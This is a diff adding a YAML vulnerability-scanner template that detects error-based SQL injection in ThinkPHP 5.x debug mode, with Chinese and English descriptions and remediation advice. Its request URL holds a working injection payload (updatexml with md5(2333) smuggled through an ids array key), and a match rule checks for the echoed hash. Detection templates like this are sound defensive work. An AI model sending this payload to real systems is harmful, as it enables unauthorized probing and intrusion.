@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-debug-ids-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /index.php?ids%5B0,UpdAtexml(0,ConcAt(0xa,Md5(2333)),0)%5D=1
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: ThinkPHP 开启调试模式时 ids 参数数组展开注入 updatexml 报错回显 md5(2333)
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f7e0b956540676a129760a3eae309294
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.8'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - sqli
+  - thinkphp
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP 调试模式 ids 参数报错注入（MD5 回显）
+    Description: |
+      ThinkPHP 5.x 开启 app_debug 时，框架把请求参数当数组 key 解析，ids[0,表达式] 形式可把
+      SQL 片段直接拼进 IN 子句，造成报错注入。
+      判定依据（**强特征回显**）：注入 updatexml(0,concat(0xa,md5(2333)),0)，若存在漏洞，
+      响应体的数据库报错信息中会出现 md5(2333)=f7e0b956540676a129760a3eae309294；正常页面
+      与已修复实例不会出现该随机散列，误报概率极低。
+      已知边界：仅适用于 app_debug 开启的 ThinkPHP 5.x；关闭调试时响应不含回显（漏报），
+      不产生误报。
+    Solution: |
+      关闭 app_debug；升级 ThinkPHP 至官方修复版本；对请求参数做白名单过滤。
+  en:
+    Name: ThinkPHP Debug Mode ids Parameter Error-based SQL Injection (MD5 Echo)
+    Description: |
+      When app_debug is enabled on ThinkPHP 5.x, framework parses request parameters as
+      array keys, so ids[0,expr] injects SQL fragments into the IN clause.
+      Detection (strong evidence): injects updatexml(0,concat(0xa,md5(2333)),0); on a
+      vulnerable instance the database error message echoes md5(2333)=
+      f7e0b956540676a129760a3eae309294. Normal pages never contain this hash, so false
+      positives are unlikely.
+      Known limits: only applies to ThinkPHP 5.x with app_debug on; with debug off the
+      response has no echo (miss, not false positive).
+    Solution: |
+      Disable app_debug; upgrade ThinkPHP to the patched version; whitelist request parameters.
